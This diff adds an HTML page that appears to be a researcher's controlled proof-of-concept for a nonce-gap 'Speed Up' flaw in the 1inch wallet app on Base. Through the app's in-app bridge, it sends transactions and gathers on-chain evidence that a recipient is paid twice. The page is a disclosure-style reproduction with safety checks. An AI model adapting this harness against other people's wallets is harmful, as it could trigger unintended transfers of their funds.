@@ -1,0 +1,467 @@
+<!doctype html>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Controlled Base nonce-gap experiment</title>
+<main>
+  <h1>Controlled Base nonce-gap experiment</h1>
+  <p>
+    Researcher-owned wallets and negligible value only. Every write requires a
+    separate stock-wallet confirmation.
+  </p>
+  <pre id="fixture"></pre>
+  <p id="status">Initializing immutable session…</p>
+  <button id="switch-base" disabled>Switch wallet context to Base</button>
+  <button id="verify" disabled>Verify Base and wallet A</button>
+  <button id="request-a" disabled>Request queued A transfer</button>
+  <button id="snapshot-before" disabled>
+    Capture A pending before Speed Up
+  </button>
+  <label
+    >Successful Speed Up transaction hash
+    <input id="speedup-hash" autocomplete="off" spellcheck="false"
+  /></label>
+  <button id="snapshot-after" disabled>
+    Capture A pending after B succeeds
+  </button>
+  <button id="filler" disabled>Release A queue</button>
+  <button id="final" disabled>Capture final public impact</button>
+  <button id="copy" disabled>Copy evidence</button>
+  <button id="download" disabled>Download evidence</button>
+  <pre id="log"></pre>
+</main>
+<script type="module">
+  const core = {"schema":"history-speedup-public-base-session/v1","sessionId":"c9c11f0d-ced5-4bea-8058-232df5d73e53","createdAt":"2026-12-02T19:22:54.766Z","publicReadRpc":"https://mainnet.base.org","chainId":8453,"chainIdHex":"0x2105","authorization":{"referenceSha256":"121ef58a7d7d758c2757b69b279372c63b3e0dbf9bc249af63cff2492ba08945","publicNetwork":true},"actors":{"a":"0xf428ab8339210fe613dee3d8d9e36482b509eba5","b":"0x0cfaede2baf2fe15d0ab5e94af7fea5e9aabd0fa","recipient":"0x8dcbaeb5911901fa19a3795b01c81ec752fbc0d8","fillerRecipient":"0xec82c7551dbc30a15e8f3a064377951144eb3021"},"prestate":{"blockNumber":"65244993","blockHash":"0x8b3f3f67c3de52be98d7456c5b4e7bb12db8b47d637099b71f8c99f43c877e5c","accounts":{"a":{"latestNonce":"0","pendingNonce":"0","balanceWei":"500000000000000","code":"0x"},"b":{"latestNonce":"1","pendingNonce":"1","balanceWei":"498853964189832","code":"0x"},"recipient":{"latestNonce":"11","pendingNonce":"11","balanceWei":"385098714494282","code":"0x"},"fillerRecipient":{"latestNonce":"0","pendingNonce":"0","balanceWei":"1000000000000","code":"0x"}}},"transactions":{"queuedA":{"from":"0xf428ab8339210fe613dee3d8d9e36482b509eba5","to":"0x8dcbaeb5911901fa19a3795b01c81ec752fbc0d8","nonce":"0x1","value":"0xe8d4a51000","data":"0x","chainId":"0x2105"},"filler":{"from":"0xf428ab8339210fe613dee3d8d9e36482b509eba5","to":"0xec82c7551dbc30a15e8f3a064377951144eb3021","nonce":"0x0","value":"0x1","data":"0x","chainId":"0x2105"}},"limits":{"maximumControlledValueWei":"100000000000000","gasReserveWei":"100000000000000"},"toolchain":{"bun":"1.4.5","ethers":"5.8.0"},"requestIds":{"chain":8453100,"switchChain":8453104,"accounts":8453101,"queuedA":8453102,"filler":8453103},"appPolicy":{"packageName":"io.oneinch.android","installerPackage":"com.android.vending","versionName":"2.25.1-g","versionCode":"686","signingCertificateSha256":"d363e2f2b08bc6a06b162e88d97e378cedc73742d433a9f6dd247b64796b6cde"},"sourceSha256":{".gitignore":"dfe55b73fd9b3b401d9dcc2c52e9b2f2fd3fc0fdea733c1331c0dbcaa45e22e6","README.md":"c4ada2cf441ba39458d682c0f0541e9db2e833c6f06f75c232a8cab19b66caba","bun.lock":"ca3e398bd276cfb4a694be2ddecc83119edbd94d80eaf250031404412d8fbf61","package.json":"f0f9b5d256de2e868d9c22be00d9ecbf78bed6ef66067ed259c10319c0a43d22","audit-package.mjs":"9bb8a0dc7a3c5c70a406d13d0b5ce90ef034bd9cb24d64693d419fba1205f486","collect-static-evidence.mjs":"0856a2a781a84ce74289f67d21a71d3fbb3b13ecab75b21a7284400cbf233110","deployment.mjs":"470c45fbc433d994129a2c994500a46481c053116845dc293ada290b3e663b95","mechanics-self-test.mjs":"c3fcb3558609ab35beeda183b9a6763cf2413c4ff0ed5d3e5e14d52588cbd894","page-template.html":"d8933dbd7d3acd43e5cf6d8c0ef5bb56fa6a6df255661c575aa4378981ee0e95","prepare-session.mjs":"53e9071527b440c8adb3773b1849d26d0df1169806d7d1793185177183d5eab5","raw-transaction.mjs":"0e17a0e172492f4d282da2ec41c2d634c5d31e26442215872728e798ebd9e928","replay-live-fixture.mjs":"a828f6e0a1e17f5932aa484e1626cc10c104a67fdc65fe4972299412f84923e7","run-observations.template.json":"5871dafcfc8ae4f3f53986db59815a74efc84a23774b36ca913bf3301ccb43c4","session-config.template.json":"32fdc7e25f42da35b918524bd51f60caa5414b258cd85b251d0df4a2a67b1ab6","static-evidence.json":"503f17bd9eeb4da360363c0698ca298d823c749cb042a6bf8c292c431611ca64","verify-public-base.mjs":"d79288c73258b555c3a0c1bbc030f952f05081b0ed343d358391f9fb16dab3f8"},"sessionCommitment":"ce950f7c463a6471885afbd50ceeee41e04a3d2100e7e6af165b7a18062811a3"};
+  const $ = (id) => document.getElementById(id);
+  let verified = false,
+    pending = false,
+    documentVerified = false;
+  const stateKey = `history-speedup:${core.sessionId}`;
+  const persisted = JSON.parse(
+    localStorage.getItem(stateKey) ||
+      '{"hashes":{},"sent":{},"snapshots":{},"records":[]}',
+  );
+  persisted.hashes ??= {};
+  persisted.sent ??= {};
+  persisted.snapshots ??= {};
+  persisted.records ??= [];
+  const records = persisted.records;
+  let seq = records.reduce((n, x) => Math.max(n, Number(x.sequence) || 0), 0);
+  function record(kind, details = {}) {
+    records.push({
+      sequence: ++seq,
+      capturedAt: new Date().toISOString(),
+      kind,
+      details,
+    });
+    persist();
+    render();
+  }
+  function persist() {
+    persisted.records = records;
+    localStorage.setItem(stateKey, JSON.stringify(persisted));
+  }
+  function render() {
+    const ready =
+      typeof window.jsBridge?.postEvmMessage === "function" &&
+      window.oneInchIOSProviderCallbacks &&
+      typeof window.oneInchIOSProviderCallbacks === "object";
+    $("switch-base").disabled = !ready || !documentVerified || pending;
+    $("request-a").disabled = !verified || pending || persisted.sent.queuedA;
+    $("snapshot-before").disabled =
+      !persisted.hashes.queuedA || pending || persisted.snapshots.before;
+    $("snapshot-after").disabled =
+      !persisted.snapshots.before || pending || persisted.snapshots.after;
+    $("filler").disabled =
+      !verified ||
+      pending ||
+      !persisted.snapshots.after ||
+      persisted.sent.filler;
+    $("final").disabled =
+      pending || !persisted.hashes.filler || persisted.snapshots.final;
+    $("copy").disabled = records.length === 0;
+    $("download").disabled = !persisted.snapshots.final;
+    $("fixture").textContent = JSON.stringify(core, null, 2);
+    $("log").textContent = JSON.stringify({ persisted, records }, null, 2);
+  }
+  function normalizeResult(value) {
+    if (value && typeof value === "object" && "result" in value)
+      return value.result;
+    return value;
+  }
+  function bridge(method, params, id) {
+    return new Promise((resolve, reject) => {
+      if (typeof window.jsBridge?.postEvmMessage !== "function")
+        return reject(new Error("stock EVM bridge unavailable"));
+      const registry = window.oneInchIOSProviderCallbacks;
+      if (!registry || typeof registry !== "object")
+        return reject(new Error("stock callback registry unavailable"));
+      const request = { jsonrpc: "2.0", id, method, params };
+      const requestJson = JSON.stringify(request);
+      registry[String(id)] = (error, result) => {
+        record("native-callback", {
+          id,
+          method,
+          error: error ?? null,
+          result: result ?? null,
+        });
+        pending = false;
+        render();
+        if (error) reject(new Error(JSON.stringify(error)));
+        else resolve(normalizeResult(result));
+      };
+      pending = true;
+      record("request-dispatched", { id, method, requestJson });
+      render();
+      window.jsBridge.postEvmMessage(requestJson);
+    });
+  }
+  async function publicRpc(method, params) {
+    const request = { jsonrpc: "2.0", id: Date.now(), method, params };
+    const response = await fetch(core.publicReadRpc, {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify(request),
+      cache: "no-store",
+    });
+    const body = await response.json();
+    if (!response.ok || body.error)
+      throw new Error(
+        `${method}: ${JSON.stringify(body.error ?? response.status)}`,
+      );
+    return body.result;
+  }
+  async function switchToBase() {
+    try {
+      verified = false;
+      const result = await bridge(
+        "wallet_switchEthereumChain",
+        [{ chainId: core.chainIdHex }],
+        core.requestIds.switchChain,
+      );
+      record("switch-chain-complete", {
+        requestedChainId: core.chainIdHex,
+        result: result ?? null,
+      });
+      $("status").textContent =
+        "BASE SWITCH COMPLETED — verify Base and wallet A";
+    } catch (error) {
+      $("status").textContent = `BASE SWITCH FAILED — ${error.message}`;
+      record("switch-chain-failed", { message: error.message });
+    }
+  }
+  async function verifyA() {
+    try {
+      verified = false;
+      const chain = String(
+        await bridge("eth_chainId", [], core.requestIds.chain),
+      ).toLowerCase();
+      if (chain !== "0x2105")
+        throw new Error(`expected Base 0x2105, received ${chain}`);
+      const accounts = await bridge(
+        "eth_accounts",
+        [],
+        core.requestIds.accounts,
+      );
+      const current = String(
+        Array.isArray(accounts) ? accounts[0] : accounts,
+      ).toLowerCase();
+      if (current !== core.actors.a)
+        throw new Error(
+          `expected wallet A ${core.actors.a}, received ${current}`,
+        );
+      verified = true;
+      $("status").textContent = "READY — Base and wallet A verified";
+      record("preflight-pass", { chainId: chain, currentAccount: current });
+    } catch (error) {
+      $("status").textContent = `PREFLIGHT FAILED — ${error.message}`;
+      record("preflight-failed", { message: error.message });
+    }
+  }
+  async function send(kind) {
+    try {
+      if (!verified || pending || persisted.sent[kind])
+        throw new Error("request is not admissible");
+      const tx =
+        kind === "queuedA"
+          ? core.transactions.queuedA
+          : core.transactions.filler;
+      const result = await bridge(
+        "eth_sendTransaction",
+        [tx],
+        kind === "queuedA" ? core.requestIds.queuedA : core.requestIds.filler,
+      );
+      const hash = String(result).toLowerCase();
+      if (!/^0x[0-9a-f]{64}$/.test(hash))
+        throw new Error(`invalid transaction hash ${hash}`);
+      persisted.sent[kind] = true;
+      persisted.hashes[kind] = hash;
+      persist();
+      record("transaction-hash", { kind, hash });
+      $("status").textContent =
+        kind === "queuedA"
+          ? "QUEUED A HASH CAPTURED — capture pending state before switching wallets"
+          : "FILLER HASH CAPTURED — wait for both A receipts";
+    } catch (error) {
+      $("status").textContent = `REQUEST FAILED — ${error.message}`;
+      record("request-failed", { kind, message: error.message });
+    }
+  }
+  async function snapshot(label) {
+    try {
+      const hash = persisted.hashes.queuedA;
+      if (!hash) throw new Error("queued A hash is unavailable");
+      const [transaction, receipt, latestBlock] = await Promise.all([
+        publicRpc("eth_getTransactionByHash", [hash]),
+        publicRpc("eth_getTransactionReceipt", [hash]),
+        publicRpc("eth_blockNumber", []),
+      ]);
+      if (receipt !== null || transaction?.blockNumber != null)
+        throw new Error("queued A transaction already has a receipt or block");
+      const details = { label, hash, latestBlock, transaction, receipt };
+      if (label === "after-speed-up-before-filler") {
+        const speedUpHash = $("speedup-hash").value.trim().toLowerCase();
+        if (!/^0x[0-9a-f]{64}$/.test(speedUpHash) || speedUpHash === hash)
+          throw new Error(
+            "enter the distinct successful Speed Up transaction hash",
+          );
+        const [speedUpTransaction, speedUpReceipt] = await Promise.all([
+          publicRpc("eth_getTransactionByHash", [speedUpHash]),
+          publicRpc("eth_getTransactionReceipt", [speedUpHash]),
+        ]);
+        if (
+          !speedUpTransaction ||
+          !speedUpReceipt ||
+          BigInt(speedUpReceipt.status) !== 1n
+        )
+          throw new Error(
+            "Speed Up transaction does not have a successful receipt",
+          );
+        const input = String(
+          speedUpTransaction.input ?? speedUpTransaction.data ?? "",
+        ).toLowerCase();
+        if (
+          String(speedUpTransaction.from).toLowerCase() !== core.actors.b ||
+          String(speedUpTransaction.to).toLowerCase() !==
+            core.actors.recipient ||
+          BigInt(speedUpTransaction.nonce) !==
+            BigInt(core.transactions.queuedA.nonce) ||
+          BigInt(speedUpTransaction.value) !==
+            BigInt(core.transactions.queuedA.value) ||
+          input !== "0x"
+        )
+          throw new Error(
+            "Speed Up transaction does not match frozen B/nonce/recipient/value/input",
+          );
+        details.speedUpHash = speedUpHash;
+        details.speedUpTransaction = speedUpTransaction;
+        details.speedUpReceipt = speedUpReceipt;
+        persisted.hashes.speedUpB = speedUpHash;
+        persisted.snapshots.after = true;
+      } else {
+        persisted.snapshots.before = true;
+      }
+      persist();
+      record("queued-a-snapshot", details);
+      $("status").textContent = `${label} snapshot captured`;
+    } catch (error) {
+      $("status").textContent = `SNAPSHOT FAILED — ${error.message}`;
+      record("snapshot-failed", { label, message: error.message });
+    }
+  }
+  async function captureFinal() {
+    try {
+      const hashA = persisted.hashes.queuedA,
+        hashB = persisted.hashes.speedUpB,
+        hashF = persisted.hashes.filler;
+      if (!hashA || !hashB || !hashF)
+        throw new Error("all three transaction hashes are required");
+      const [txA, txB, txF, receiptA, receiptB, receiptF] = await Promise.all([
+        publicRpc("eth_getTransactionByHash", [hashA]),
+        publicRpc("eth_getTransactionByHash", [hashB]),
+        publicRpc("eth_getTransactionByHash", [hashF]),
+        publicRpc("eth_getTransactionReceipt", [hashA]),
+        publicRpc("eth_getTransactionReceipt", [hashB]),
+        publicRpc("eth_getTransactionReceipt", [hashF]),
+      ]);
+      for (const [name, tx, receipt] of [
+        ["queuedA", txA, receiptA],
+        ["speedUpB", txB, receiptB],
+        ["filler", txF, receiptF],
+      ])
+        if (!tx || !receipt || BigInt(receipt.status) !== 1n)
+          throw new Error(`${name} is not finalized successfully`);
+      const n = BigInt(core.prestate.accounts.a.latestNonce),
+        value = BigInt(core.transactions.queuedA.value),
+        fillerValue = BigInt(core.transactions.filler.value),
+        input = (x) => String(x.input ?? x.data ?? "").toLowerCase();
+      if (
+        String(txA.from).toLowerCase() !== core.actors.a ||
+        String(txB.from).toLowerCase() !== core.actors.b ||
+        String(txF.from).toLowerCase() !== core.actors.a
+      )
+        throw new Error("final signer assignment is not A/B/A");
+      if (
+        BigInt(txA.nonce) !== n + 1n ||
+        BigInt(txB.nonce) !== n + 1n ||
+        BigInt(txF.nonce) !== n
+      )
+        throw new Error("final nonce assignment is not n+1/n+1/n");
+      if (
+        String(txA.to).toLowerCase() !== core.actors.recipient ||
+        String(txB.to).toLowerCase() !== core.actors.recipient ||
+        String(txF.to).toLowerCase() !== core.actors.fillerRecipient ||
+        BigInt(txA.value) !== value ||
+        BigInt(txB.value) !== value ||
+        BigInt(txF.value) !== fillerValue ||
+        input(txA) !== "0x" ||
+        input(txB) !== "0x" ||
+        input(txF) !== "0x"
+      )
+        throw new Error("final transaction fields differ from the frozen plan");
+      const order = (x) => [BigInt(x.blockNumber), BigInt(x.transactionIndex)],
+        le = (x, y) => x[0] < y[0] || (x[0] === y[0] && x[1] <= y[1]);
+      if (
+        !le(order(receiptB), order(receiptF)) ||
+        !le(order(receiptF), order(receiptA))
+      )
+        throw new Error("final order is not T_B -> filler -> T_A");
+      const preTag = `0x${BigInt(core.prestate.blockNumber).toString(16)}`,
+        finalTag = receiptA.blockNumber;
+      const [preR, postR, preF, postF, nonceA, nonceB] = await Promise.all([
+        publicRpc("eth_getBalance", [core.actors.recipient, preTag]),
+        publicRpc("eth_getBalance", [core.actors.recipient, finalTag]),
+        publicRpc("eth_getBalance", [core.actors.fillerRecipient, preTag]),
+        publicRpc("eth_getBalance", [core.actors.fillerRecipient, finalTag]),
+        publicRpc("eth_getTransactionCount", [core.actors.a, finalTag]),
+        publicRpc("eth_getTransactionCount", [core.actors.b, finalTag]),
+      ]);
+      const recipientDelta = BigInt(postR) - BigInt(preR),
+        fillerDelta = BigInt(postF) - BigInt(preF);
+      if (
+        recipientDelta !== 2n * value ||
+        fillerDelta !== fillerValue ||
+        BigInt(nonceA) !== n + 2n ||
+        BigInt(nonceB) !== n + 2n
+      )
+        throw new Error("final balance or nonce impact differs from 2V/W/n+2");
+      const details = {
+        result: "PASS",
+        hashes: { queuedA: hashA, speedUpB: hashB, filler: hashF },
+        transactions: { queuedA: txA, speedUpB: txB, filler: txF },
+        receipts: { queuedA: receiptA, speedUpB: receiptB, filler: receiptF },
+        balances: {
+          recipient: {
+            before: preR,
+            after: postR,
+            deltaWei: recipientDelta.toString(),
+          },
+          fillerRecipient: {
+            before: preF,
+            after: postF,
+            deltaWei: fillerDelta.toString(),
+          },
+        },
+        finalNonces: {
+          a: BigInt(nonceA).toString(),
+          b: BigInt(nonceB).toString(),
+        },
+      };
+      persisted.snapshots.final = true;
+      persist();
+      record("final-impact", details);
+      $("status").textContent =
+        `FINAL IMPACT CAPTURED — recipient delta ${recipientDelta} wei = 2V`;
+    } catch (error) {
+      $("status").textContent = `FINAL CAPTURE FAILED — ${error.message}`;
+      record("final-capture-failed", { message: error.message });
+    }
+  }
+  function evidence() {
+    return {
+      schema: "history-speedup-public-page-evidence/v1",
+      generatedAt: new Date().toISOString(),
+      core,
+      page: {
+        origin: location.origin,
+        href: location.href,
+        referrer: document.referrer,
+        userAgent: navigator.userAgent,
+        bridge: {
+          jsBridgeType: typeof window.jsBridge,
+          postEvmMessageType: typeof window.jsBridge?.postEvmMessage,
+          callbackRegistryType: typeof window.oneInchIOSProviderCallbacks,
+        },
+      },
+      persisted,
+      records,
+    };
+  }
+  $("switch-base").onclick = switchToBase;
+  $("verify").onclick = verifyA;
+  $("request-a").onclick = () => send("queuedA");
+  $("snapshot-before").onclick = () => snapshot("before-speed-up");
+  $("snapshot-after").onclick = () => snapshot("after-speed-up-before-filler");
+  $("filler").onclick = () => send("filler");
+  $("final").onclick = captureFinal;
+  $("copy").onclick = async () =>
+    navigator.clipboard.writeText(JSON.stringify(evidence(), null, 2));
+  $("download").onclick = () => {
+    const blob = new Blob([JSON.stringify(evidence(), null, 2) + "\n"], {
+      type: "application/json",
+    });
+    const a = document.createElement("a");
+    a.href = URL.createObjectURL(blob);
+    a.download = `${core.sessionId}-page-evidence.json`;
+    a.click();
+    URL.revokeObjectURL(a.href);
+  };
+  async function verifyDocument() {
+    try {
+      const response = await fetch(location.href, {
+        cache: "no-store",
+        redirect: "error",
+      });
+      const bytes = new Uint8Array(await response.arrayBuffer());
+      const digest = [
+        ...new Uint8Array(await crypto.subtle.digest("SHA-256", bytes)),
+      ]
+        .map((x) => x.toString(16).padStart(2, "0"))
+        .join("");
+      const expected = location.pathname
+        .split("/")
+        .pop()
+        .replace(/\.html$/, "");
+      if (!response.ok)
+        throw new Error(`document returned HTTP ${response.status}`);
+      if (digest !== expected)
+        throw new Error(`document hash ${digest} != filename ${expected}`);
+      const registrations = navigator.serviceWorker
+        ? await navigator.serviceWorker.getRegistrations()
+        : [];
+      const serviceWorkerControlled = Boolean(
+        navigator.serviceWorker?.controller,
+      );
+      if (serviceWorkerControlled || registrations.length !== 0)
+        throw new Error("service worker control or registration is present");
+      documentVerified = true;
+      record("document-identity", {
+        bytes: bytes.length,
+        sha256: digest,
+        responseUrl: response.url,
+        status: response.status,
+        contentType: response.headers.get("content-type") ?? "",
+        serviceWorkerControlled,
+        serviceWorkerRegistrationCount: registrations.length,
+      });
+      $("status").textContent =
+        "DOCUMENT VERIFIED — switch wallet context to Base, then verify wallet A";
+      render();
+    } catch (error) {
+      $("status").textContent =
+        `DOCUMENT VERIFICATION FAILED — ${error.message}`;
+      record("document-verification-failed", { message: error.message });
+    }
+  }
+  render();
+  void verifyDocument();
+</script>
